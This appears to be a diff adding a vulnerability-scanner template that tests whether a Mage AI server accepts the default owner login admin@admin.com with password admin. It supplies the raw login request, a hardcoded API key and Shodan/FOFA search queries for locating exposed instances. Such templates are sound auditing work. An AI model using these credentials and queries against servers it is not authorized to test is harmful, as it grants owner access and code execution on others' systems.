@@ -1,0 +1,47 @@
+id: mageai-default-login
+
+info:
+  name: Mage AI - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Mage AI creates the owner account admin@admin.com with the password admin when user authentication is enabled and DEFAULT_OWNER_EMAIL and DEFAULT_OWNER_PASSWORD are not set. An attacker who logs in with these credentials gets owner access to the data pipeline tool and can edit and run pipeline code on the server.
+  reference:
+    - https://github.com/mage-ai/mage-ai/blob/0.9.79/mage_ai/settings/server.py
+    - https://docs.mage.ai/production/authentication/overview
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:mage:mage-ai:*:*:*:*:*:python:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: mage
+    product: mage-ai
+    shodan-query: http.title:"Mage"
+    fofa-query: title="Mage"
+  tags: mage-ai,default-login
+
+variables:
+  username: "admin@admin.com"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /api/sessions HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        X-API-KEY: zkWlN0PkIKSN0C11CfUHUj84OT5XOJ6tDZ6bDRO2
+
+        {"session":{"email":"{{username}}","password":"{{password}}"}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"session\"\\s*:\\s*\\{\\s*\"expires\"", body)'
+          - 'regex("\"token\"\\s*:\\s*\"eyJ[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\"", body)'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
